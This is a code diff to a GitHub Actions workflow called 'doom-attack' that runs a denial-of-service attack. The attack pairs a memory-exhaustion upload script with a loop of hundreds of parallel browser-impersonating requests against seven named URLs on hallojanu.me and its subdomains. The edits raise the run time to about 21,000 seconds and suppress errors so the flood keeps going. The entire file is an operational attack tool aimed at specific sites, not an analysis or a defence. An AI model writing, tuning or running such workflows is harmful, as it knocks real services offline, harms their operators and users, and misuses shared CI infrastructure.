@@ -5,7 +5,7 @@ on:
 
 concurrency:
   group: doom-attack
-  cancel-in-progress: false
+  cancel-in-progress: true
 
 jobs:
   melt:
@@ -22,27 +22,32 @@ jobs:
           node-version: 20
       - name: setup curl-impersonate
         run: |
-          sudo apt-get install -y -q libnss3 nss-plugin-pem ca-certificates >/dev/null 2>&1 || true
+          set +e
+          sudo apt-get install -y -q libnss3 nss-plugin-pem ca-certificates >/dev/null 2>&1
           curl -sL https://github.com/lwthiker/curl-impersonate/releases/download/v0.6.1/curl-impersonate-v0.6.1.x86_64-linux-gnu.tar.gz -o ci.tar.gz
           tar xzf ci.tar.gz
           WRAP=$(find . -maxdepth 3 -name 'curl_chrome116' -type f | head -1)
-          chmod +x "$WRAP"
-          echo "WRAP=$PWD/$WRAP" >> "$GITHUB_ENV"
-      - name: RAM bomb (2x10MB multer memoryStorage) + SSR burn all 7
+          chmod +x "$WRAP" 2>/dev/null
+          if [ ! -x "$WRAP" ]; then WRAP=curl; fi
+          echo "WRAP=$WRAP" >> "$GITHUB_ENV"
+          exit 0
+      - name: RAM bomb + SSR burn all 7
         run: |
-          ulimit -n 65535 || true
-          node fill.mjs -c 200 -z 19800 > fill.log 2>&1 &
+          set +e
+          ulimit -n 65535
+          node fill.mjs -c 120 -z 21000 > fill.log 2>&1 &
           FILLPID=$!
-          echo "fill started pid $FILLPID"
+          echo "fill started pid $FILLPID wrap=$WRAP"
           URLS="https://sampaimana.hallojanu.me/api/cases https://sampaimana.hallojanu.me/ https://hallojanu.me/api/projects https://hallojanu.me/ https://gamblerisk.hallojanu.me/ https://tapakgeo.hallojanu.me/ https://ascard.hallojanu.me/"
-          END=$((SECONDS + 19800))
+          END=$((SECONDS + 21000))
           while [ $SECONDS -lt $END ]; do
             for u in $URLS; do
-              seq 400 | xargs -P 400 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 120 &
+              seq 300 | xargs -P 300 -I{} "$WRAP" "$u?x=${RANDOM}${{ matrix.shard }}{}" -o /dev/null -s --max-time 120 &
             done
             wait
             echo "[ssr cycle done shard ${{ matrix.shard }}]"
           done
-          kill $FILLPID 2>/dev/null || true
+          kill $FILLPID 2>/dev/null
           echo "=== fill.log tail ==="
-          tail -5 fill.log 2>/dev/null || true
+          tail -5 fill.log 2>/dev/null
+          exit 0
